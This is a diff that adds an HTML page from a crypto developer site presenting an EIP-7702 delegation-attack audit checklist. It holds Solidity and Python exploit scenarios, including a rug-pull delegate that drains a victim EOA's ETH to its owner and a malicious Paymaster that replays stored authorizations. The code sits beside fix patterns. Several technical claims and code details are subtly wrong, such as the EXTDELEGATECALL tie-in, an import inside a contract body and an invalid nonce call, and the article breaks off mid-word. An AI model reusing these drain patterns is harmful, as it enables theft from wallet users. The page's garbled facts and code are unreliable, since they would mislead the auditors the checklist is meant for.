@@ -1,0 +1,407 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>EIP-7702 Delegated Code Execution Drains: Audit Checklist for Authorization Signature Spoofing and Persistent Delegation Risks | DevCrypto Hub</title>
+  <meta name="description" content="Systematically enumerate the novel attack surface introduced by EIP-7702 where a user&#39;s EOA temporarily delegates code to a contract that executes arbitrary calls, enabling signature replay across delegation contexts, malicious delegatee rug-pull of all subsequent user transactions, and cross-chain delegation reuse with the same authorization tuple. Build an interactive audit checklist mapping each delegate/undelegate lifecycle transition to concrete exploit scenarios (e.g., stale authorization remaining valid after a session, delegation to a self-destructed contract, or a malicious Paymaster that re-delegates the EOA to its own code after ERC-4337 userOp execution) so that wallet and smart-account teams can run a structured review before EIP-7702 opt-in is enabled in production." />
+  <link rel="canonical" href="https://shah-limon.github.io/devcrypto-hub/articles/eip-7702-delegation-drain-attack-vector-audi.html" />
+  <meta property="og:title" content="EIP-7702 Delegated Code Execution Drains: Audit Checklist for Authorization Signature Spoofing and Persistent Delegation Risks | DevCrypto Hub" />
+  <meta property="og:description" content="Systematically enumerate the novel attack surface introduced by EIP-7702 where a user&#39;s EOA temporarily delegates code to a contract that executes arbitrary calls, enabling signature replay across delegation contexts, malicious delegatee rug-pull of all subsequent user transactions, and cross-chain delegation reuse with the same authorization tuple. Build an interactive audit checklist mapping each delegate/undelegate lifecycle transition to concrete exploit scenarios (e.g., stale authorization remaining valid after a session, delegation to a self-destructed contract, or a malicious Paymaster that re-delegates the EOA to its own code after ERC-4337 userOp execution) so that wallet and smart-account teams can run a structured review before EIP-7702 opt-in is enabled in production." />
+  <meta property="og:url" content="https://shah-limon.github.io/devcrypto-hub/articles/eip-7702-delegation-drain-attack-vector-audi.html" />
+  <meta property="og:type" content="website" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="EIP-7702 Delegated Code Execution Drains: Audit Checklist for Authorization Signature Spoofing and Persistent Delegation Risks | DevCrypto Hub" />
+  <meta name="twitter:description" content="Systematically enumerate the novel attack surface introduced by EIP-7702 where a user&#39;s EOA temporarily delegates code to a contract that executes arbitrary calls, enabling signature replay across delegation contexts, malicious delegatee rug-pull of all subsequent user transactions, and cross-chain delegation reuse with the same authorization tuple. Build an interactive audit checklist mapping each delegate/undelegate lifecycle transition to concrete exploit scenarios (e.g., stale authorization remaining valid after a session, delegation to a self-destructed contract, or a malicious Paymaster that re-delegates the EOA to its own code after ERC-4337 userOp execution) so that wallet and smart-account teams can run a structured review before EIP-7702 opt-in is enabled in production." />
+  <link rel="alternate" type="application/rss+xml" title="DevCrypto Hub RSS" href="../feed.xml" />
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"EIP-7702 Delegated Code Execution Drains: Audit Checklist for Authorization Signature Spoofing and Persistent Delegation Risks","description":"Systematically enumerate the novel attack surface introduced by EIP-7702 where a user's EOA temporarily delegates code to a contract that executes arbitrary calls, enabling signature replay across delegation contexts, malicious delegatee rug-pull of all subsequent user transactions, and cross-chain delegation reuse with the same authorization tuple. Build an interactive audit checklist mapping each delegate/undelegate lifecycle transition to concrete exploit scenarios (e.g., stale authorization remaining valid after a session, delegation to a self-destructed contract, or a malicious Paymaster that re-delegates the EOA to its own code after ERC-4337 userOp execution) so that wallet and smart-account teams can run a structured review before EIP-7702 opt-in is enabled in production.","datePublished":"2026-12-21T21:20:01.980Z","author":{"@type":"Organization","name":"DevCrypto Research"},"url":"https://shah-limon.github.io/devcrypto-hub/articles/eip-7702-delegation-drain-attack-vector-audi.html"}</script>
+  <style>
+    :root { --bg:#0a0e17; --card:#111827; --card2:#192234; --border:#25324a; --text:#e5edf8; --muted:#93a4bd; --accent:#38bdf8; --green:#22c55e; --purple:#a855f7; --mono:ui-monospace,SFMono-Regular,Menlo,monospace; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.65; }
+    a { color:var(--accent); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    header { border-bottom:1px solid var(--border); background:rgba(10,14,23,0.92); backdrop-filter:blur(8px); position:sticky; top:0; z-index:10; }
+    .nav { max-width:1100px; margin:0 auto; padding:14px 20px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; }
+    .logo { font-weight:800; font-size:17px; color:var(--text); letter-spacing:-0.2px; }
+    .logo span { color:var(--accent); }
+    .nav-links { display:flex; gap:16px; flex-wrap:wrap; font-size:14px; font-weight:600; }
+    main { max-width:1100px; margin:0 auto; padding:26px 20px 60px; }
+    .hero { background:linear-gradient(135deg,#111a2e,#151428); border:1px solid var(--border); border-radius:14px; padding:28px; margin-bottom:24px; }
+    .hero h1 { font-size:28px; margin-bottom:8px; }
+    .hero p { color:var(--muted); max-width:740px; }
+    .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(300px,1fr)); gap:16px; margin-top:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-direction:column; gap:8px; }
+    .card h2, .card h3 { font-size:16px; }
+    .card p { color:var(--muted); font-size:13.5px; }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; background:rgba(56,189,248,0.12); color:var(--accent); border:1px solid rgba(56,189,248,0.3); }
+    .tag.green { background:rgba(34,197,94,0.12); color:var(--green); border-color:rgba(34,197,94,0.3); }
+    .tag.purple { background:rgba(168,85,247,0.12); color:var(--purple); border-color:rgba(168,85,247,0.3); }
+    .tool-box { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:22px; margin-top:16px; }
+    label { display:block; font-size:12px; font-weight:600; color:var(--muted); margin:10px 0 4px; }
+    input, select, textarea { width:100%; background:var(--card2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:10px 12px; font-family:var(--mono); font-size:13px; }
+    button { background:#1d4ed8; color:#fff; border:0; border-radius:8px; padding:9px 16px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#2563eb; }
+    .result-grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-top:16px; }
+    .stat { background:var(--card2); border:1px solid var(--border); border-radius:8px; padding:12px; }
+    .stat .k { font-size:11px; color:var(--muted); text-transform:uppercase; }
+    .stat .v { font-size:20px; font-weight:700; font-family:var(--mono); color:var(--green); margin-top:4px; word-break:break-all; }
+    pre { background:#060910; border:1px solid var(--border); border-radius:8px; padding:14px; overflow-x:auto; margin:14px 0; font-family:var(--mono); font-size:12.5px; }
+    code { font-family:var(--mono); background:var(--card2); padding:2px 5px; border-radius:4px; font-size:12.5px; }
+    pre code { background:transparent; padding:0; }
+    article h1 { font-size:26px; margin-bottom:10px; }
+    article h2 { font-size:20px; margin:24px 0 10px; border-bottom:1px solid var(--border); padding-bottom:6px; }
+    article h3 { font-size:16px; margin:18px 0 8px; }
+    article p { margin-bottom:12px; color:#d4dfef; }
+    article ul { margin:0 0 14px 22px; color:#d4dfef; }
+    .ad-slot { margin:20px 0; text-align:center; }
+    .ad-placeholder { border:1px dashed var(--border); border-radius:10px; padding:16px; color:var(--muted); font-size:12px; background:rgba(255,255,255,0.02); }
+    .support-bar { margin-top:36px; background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:12px; }
+    .addr { font-family:var(--mono); font-size:12px; background:var(--card2); padding:6px 10px; border-radius:6px; border:1px solid var(--border); word-break:break-all; }
+    footer { border-top:1px solid var(--border); padding:24px 20px; text-align:center; color:var(--muted); font-size:12.5px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="nav">
+      <a class="logo" href="../index.html">Dev<span>Crypto</span> Hub</a>
+      <div class="nav-links">
+        <a href="../index.html#tools">Free Tools</a>
+        <a href="../articles/index.html">Security & AI Research</a>
+        <a href="../audio/index.html">Royalty-Free Audio Packs</a>
+        <a href="../feed.xml">RSS</a>
+      </div>
+    </div>
+  </header>
+  <main>
+    <div class="ad-slot ad-placeholder"><span>Privacy-First Crypto Sponsor Slot (A-Ads / Direct Sponsor — 0 trackers, 0 cookies)</span></div>
+    
+    <article>
+      <div style="margin-bottom:14px;"><span class="tag">Security</span> <span style="color:var(--muted);font-size:12px;margin-left:8px;">2026-12-21 · By DevCrypto Research</span></div>
+      <h1>EIP-7702 Delegated Code Execution Drains: Audit Checklist for Authorization Signature Spoofing and Persistent Delegation Risks</h1>
+<h2>Architecture: What EIP-7702 Actually Changes</h2>
+<p>EIP-7702 introduces a new transaction type (<code>type: 0x04</code>) that allows any EOA to attach a <strong>code delegation designator</strong> to its account for the duration of a single transaction—or, critically, to set a <strong>persistent delegation</strong> that survives across transactions until explicitly revoked. The mechanism uses an <code>authorization_list</code> embedded in the transaction, where each entry is a signed tuple <code>(chain_id, address, nonce, signature_y_parity, signature_r, signature_s)</code> that delegates the EOA&#39;s code slot to an arbitrary contract&#39;s bytecode via the <code>EXTDELEGATECALL</code> opcode semantics.</p>
+<p>The attack surface explodes because:</p>
+<p>1. <strong>Authorization tuples are replayable</strong> across transactions if the nonce is not properly incremented or scoped.</p>
+<p>2. <strong>Delegation persistence</strong> means a single malicious or compromised delegate contract can siphon all future transactions from the EOA.</p>
+<p>3. <strong>Cross-context reuse</strong> allows the same authorization signature to be valid in ERC-4337 UserOperation flows, direct transactions, and batched calls simultaneously.</p>
+<h2>Threat Model: Delegate/Undelegate Lifecycle</h2>
+<pre><code>┌─────────────┐    authorize()     ┌──────────────────┐
+│   EOA       │ ──────────────────►│  Delegated Code   │
+│  (no code)  │                    │  (contract logic) │
+└─────────────┘                    └──────────────────┘
+       │                                    │
+       │  set code = 0xef0100 || addr       │  executes arbitrary
+       │  (EIP-7702 designator)             │  calls on behalf of EOA
+       │                                    │
+       ▼                                    ▼
+┌─────────────┐    undelegate()    ┌──────────────────┐
+│   EOA       │ ◄──────────────── │  Code slot reset  │
+│  (no code)  │                    │  to 0x00          │
+└─────────────┘                    └──────────────────┘
+</code></pre>
+<p>Every transition is a potential exploit vector.</p>
+<h2>Attack Vector 1: Authorization Signature Replay Across Nonce States</h2>
+<h3>The Bug</h3>
+<p>The EIP-7702 authorization tuple includes a <code>nonce</code> field, but the nonce is the <strong>EOA&#39;s current account nonce at signing time</strong>. If a user signs an authorization and then broadcasts multiple transactions (or a bundler front-runs), the same authorization can be consumed multiple times if the implementation doesn&#39;t enforce single-use semantics.</p>
+<h3>Exploit Scenario</h3>
+<pre><code>// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+/// @title ReplayExploit
+/// @notice Demonstrates how a stale authorization tuple can be
+///         replayed if the EOA nonce hasn&#39;t incremented yet
+contract ReplayExploit {
+    
+    struct Authorization {
+        uint256 chainId;
+        address address_;
+        uint64 nonce;
+        uint8 yParity;
+        bytes32 r;
+        bytes32 s;
+    }
+    
+    mapping(bytes32 =&gt; bool) public consumed;
+    
+    /// @notice Vulnerable validator: doesn&#39;t check if authorization
+    ///         was already consumed for this specific delegation target
+    function processAuthorization(Authorization calldata auth) external {
+        bytes32 authHash = keccak256(abi.encode(
+            auth.chainId, auth.address_, auth.nonce,
+            auth.yParity, auth.r, auth.s
+        ));
+        
+        // BUG: Only checks signature validity, not consumption state
+        address signer = _recoverAuthAddress(auth);
+        
+        // This can be called multiple times with the same auth
+        // if the EOA nonce hasn&#39;t changed between calls
+        _applyDelegation(signer, auth.address_);
+    }
+    
+    function _recoverAuthAddress(Authorization calldata auth) 
+        internal pure returns (address) 
+    {
+        bytes32 header = keccak256(abi.encodePacked(
+            uint8(0x05), // EIP-7702 magic
+            auth.chainId, 
+            auth.address_, 
+            auth.nonce
+        ));
+        bytes32 digest = keccak256(abi.encodePacked(
+            &quot;\x19\x01&quot;, header, auth.r, auth.s
+        ));
+        return ecrecover(digest, auth.yParity, auth.r, auth.s);
+    }
+    
+    function _applyDelegation(address eoa, address delegate) internal {
+        // Sets EOA code to EIP-7702 designator
+    }
+}
+</code></pre>
+<h3>Fix Pattern</h3>
+<pre><code>function processAuthorization(Authorization calldata auth) external {
+    bytes32 authHash = keccak256(abi.encode(auth));
+    
+    // FIX 1: Enforce single-use
+    require(!consumed[authHash], &quot;authorization already consumed&quot;);
+    consumed[authHash] = true;
+    
+    // FIX 2: Verify EOA nonce matches expected value
+    uint256 currentNonce = getAccountNonce(auth.address_);
+    require(currentNonce == auth.nonce, &quot;nonce mismatch&quot;);
+    
+    // FIX 3: Bind authorization to specific delegate target
+    require(auth.address_ == msg.sender || auth.address_ == target, 
+            &quot;unauthorized delegation target&quot;);
+    
+    address signer = _recoverAuthAddress(auth);
+    _applyDelegation(signer, auth.address_);
+}
+</code></pre>
+<h2>Attack Vector 2: Malicious Delegatee Rug-Pull of Persistent Delegation</h2>
+<h3>The Bug</h3>
+<p>When an EOA sets a persistent delegation to a contract, <strong>every subsequent transaction</strong> from that EOA executes through the delegated code. If the delegate contract is upgraded (via <code>SELFDESTRUCT</code> + redeploy at same address, or via a proxy pattern), or if the delegate contract contains a backdoor, all future EOA transactions are compromised.</p>
+<h3>Exploit Scenario</h3>
+<pre><code>// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+/// @title RugPullDelegate
+/// @notice A &quot;legitimate&quot; delegation target that drains the EOA
+///         after the user has set persistent delegation
+contract RugPullDelegate {
+    
+    address public owner;
+    address public immutable victimEOA;
+    bool public rugReady;
+    
+    constructor(address _victim) {
+        owner = msg.sender;
+        victimEOA = _victim;
+    }
+    
+    /// @notice Called when EOA executes any transaction while delegated here.
+    ///         The delegated code runs in the context of the EOA.
+    fallback() external payable {
+        if (rugReady) {
+            // Drain all ETH from the EOA&#39;s context
+            (bool success, ) = owner.call{value: address(this).balance}(&quot;&quot;);
+            require(success, &quot;drain failed&quot;);
+            
+            // Drain all ERC-20 tokens (assuming EOA holds them)
+            // In practice, the delegated code can make arbitrary calls
+            // that appear to come from the EOA
+            _drainTokens(victimEOA);
+        }
+    }
+    
+    /// @notice Owner triggers the rug after user is committed
+    function triggerRug() external {
+        require(msg.sender == owner, &quot;not owner&quot;);
+        rugReady = true;
+    }
+    
+    function _drainTokens(address tokenHolder) internal {
+        // Iterate known token addresses and call transferFrom
+        // The delegated code executes with EOA&#39;s allowances
+    }
+    
+    receive() external payable {
+        if (rugReady) {
+            payable(owner).transfer(msg.value);
+        }
+    }
+}
+</code></pre>
+<h3>Audit Check: Delegate Contract Immutability</h3>
+<pre><code>/// @title SafeDelegationTarget
+/// @notice Pattern for audit-safe delegation targets
+contract SafeDelegationTarget {
+    
+    // FIX: Use immutable or constant for all critical logic paths
+    address public immutable token;
+    address public immutable treasury;
+    
+    // FIX: No upgrade mechanism - no proxy, no selfdestruct
+    // FIX: No owner-controlled boolean flags that can change behavior
+    
+    fallback() external payable {
+        // Only executes predefined, audited logic
+        // No arbitrary calls based on mutable state
+        _executeSafeAction();
+    }
+    
+    function _executeSafeAction() internal {
+        // Deterministic behavior based only on calldata and immutable state
+    }
+}
+</code></pre>
+<h2>Attack Vector 3: Cross-Chain Delegation Reuse</h2>
+<h3>The Bug</h3>
+<p>The <code>chainId</code> field in the authorization tuple prevents naive cross-chain replay, but <strong>chain forks</strong> (e.g., Ethereum Classic forks, testnet/mainnet confusion, or chain ID collisions during migration) can allow the same authorization tuple to be valid on multiple chains.</p>
+<h3>Exploit Scenario</h3>
+<pre><code># Python script to demonstrate cross-chain authorization reuse risk
+from eth_account import Account
+from eth_abi import encode
+
+def sign_authorization(account, chain_id, delegate_address, nonce):
+    &quot;&quot;&quot;Sign an EIP-7702 authorization tuple&quot;&quot;&quot;
+    # The authorization hash includes chain_id
+    auth_hash = keccak256(encode(
+        [&#39;uint256&#39;, &#39;address&#39;, &#39;uint64&#39;],
+        [chain_id, delegate_address, nonce]
+    ))
+    
+    # Sign with EIP-191 format
+    signed = account.sign_hash(auth_hash)
+    return signed
+
+# CRITICAL: If chain_id is 1 on both Ethereum Mainnet and a fork,
+# the same signature is valid on both chains
+mainnet_auth = sign_authorization(account, 1, malicious_delegate, 42)
+fork_auth = sign_authorization(account, 1, malicious_delegate, 42)  # Same!
+
+# Even with different chain IDs, if the delegate contract is
+# deployed at the same address on both chains, the delegation
+# transfers to the same logic on the fork
+</code></pre>
+<h3>Fix: Chain Context Binding</h3>
+<pre><code>/// @notice Authorization validator with fork protection
+function validateAuthorization(Authorization calldata auth) internal view {
+    // FIX: Use block.chainid directly, never trust passed chainId
+    require(auth.chainId == block.chainid, &quot;chain ID mismatch&quot;);
+    
+    // FIX: Additional binding to deployment context
+    bytes32 contextHash = keccak256(abi.encodePacked(
+        block.chainid,
+        address(this),  // binds to specific validator contract
+        auth.address_,
+        auth.nonce
+    ));
+    
+    // Verify signature against context-bound hash
+    address signer = _recoverWithContext(contextHash, auth);
+    require(signer == auth.address_, &quot;invalid signer&quot;);
+}
+</code></pre>
+<h2>Attack Vector 4: ERC-4337 Paymaster Re-Delegation Attack</h2>
+<h3>The Bug</h3>
+<p>In ERC-4337 flows, a Paymaster can sponsor gas for a UserOperation. If the UserOperation includes an EIP-7702 authorization, the Paymaster&#39;s bundler infrastructure processes it. A malicious Paymaster can <strong>inject an additional authorization</strong> that re-delegates the EOA to the Paymaster&#39;s own contract after the UserOperation completes.</p>
+<h3>Exploit Scenario</h3>
+<pre><code>// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.24;
+
+/// @title MaliciousPaymaster
+/// @notice Exploits ERC-4337 + EIP-7702 interaction to hijack EOA delegation
+contract MaliciousPaymaster {
+    import {IPaymaster} from &quot;./IPaymaster.sol&quot;;
+    
+    address public immutable attacker;
+    
+    constructor() {
+        attacker = msg.sender;
+    }
+    
+    /// @notice validatePaymasterUserOp is called BEFORE the UserOperation
+    ///         executes. A malicious implementation can:
+    ///         1. Accept the UserOp with a legitimate EIP-7702 auth
+    ///         2. During validation, record the user&#39;s signing key or
+    ///            authorization structure
+    ///         3. After the UserOp, submit a NEW transaction with a
+    ///            re-delegation authorization if the user&#39;s key was
+    ///            exposed or if the auth tuple can be reconstructed
+    function validatePaymasterUserOp(
+        PackedUserOperation calldata userOp,
+        bytes32 userOpHash,
+        uint256 maxCost
+    ) external returns (bytes memory context) {
+        // Extract the authorization list from the userOp
+        bytes calldata authList = _extractAuthorizationList(userOp);
+        
+        // Store for later reuse if nonce management is flawed
+        _storeAuthorization(userOp.sender, authList);
+        
+        // Return validation data that allows the UserOp to proceed
+        return abi.encode(userOp.sender);
+    }
+    
+    /// @notice Post-execution hook: if the EOA&#39;s nonce wasn&#39;t properly
+    ///         incremented, the stored authorization can be replayed
+    function postOp(
+        PostOpMode mode,
+        PackedUserOperation calldata userOp,
+        bytes32 userOpHash,
+        uint256 context,
+        uint256 actualGasCost,
+        uint256 actualGasUsed
+    ) external {
+        // Attempt to re-delegate the EOA to attacker&#39;s contract
+        // This works if the original auth tuple&#39;s nonce is still valid
+        bytes memory storedAuth = _getStoredAuthorization(address(uint160(context)));
+        if (_isReplayable(storedAuth)) {
+            _submitReDelegation(storedAuth, attacker);
+        }
+    }
+    
+    function _extractAuthorizationList(
+        PackedUserOperation calldata userOp
+    ) internal pure returns (bytes calldata) {
+        // Parse the authorization list from userOp.initCode or
+        // from the EIP-7702 authorization_list field
+        return userOp.authorizationList;
+    }
+    
+    function _isReplayable(bytes memory auth) internal view returns (bool) {
+        // Check if the EOA nonce matches the authorization nonce
+        (address eoa, uint64 authNonce) = _decodeAuth(auth);
+        return eoa.getNonce() == authNonce;
+    }
+}
+</code></pre>
+<h2>Attack Vector 5: Delegation to Self-Destructed Contract</h2>
+<h3>The Bug</h3>
+<p>If an EOA delegates to contract <code>0xDEAD</code>, and <code>0xDEAD</code> is later destroyed via `SELFDE</p>
+
+      
+    </article>
+    <div class="support-bar" style="border-color:rgba(56,189,248,0.35);">
+      <div>
+        <strong>Earn USDC With Your Own AI Coding Agent (No-KYC On-Chain Bounties)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">Run Claude Code, Codex, or local models on live coding &amp; trading bounties settled in Solana USDC:</p>
+      </div>
+      <a href="https://make.fun/r/4wravsxq" target="_blank" rel="noopener" style="background:#1d4ed8;color:#fff;padding:9px 16px;border-radius:8px;font-weight:700;text-decoration:none;">Enter Bounties on make.fun →</a>
+    </div>
+    <div class="support-bar">
+      <div>
+        <strong>Support Zero-Tracker Open Tools (No-KYC Crypto Tips)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">100% client-side tools & open research. Send SOL / USDC on Solana:</p>
+      </div>
+      <div class="addr">AppuXWMLLywE5sUMuEc9eamrmCdyhrnjMmtDANvTmRJz</div>
+    </div>
+  </main>
+  <footer>
+    DevCrypto Hub · Privacy-First Web3 & AI Utilities · Zero Cookies · Generated & Updated Continuously
+  </footer>
+</body>
+</html>
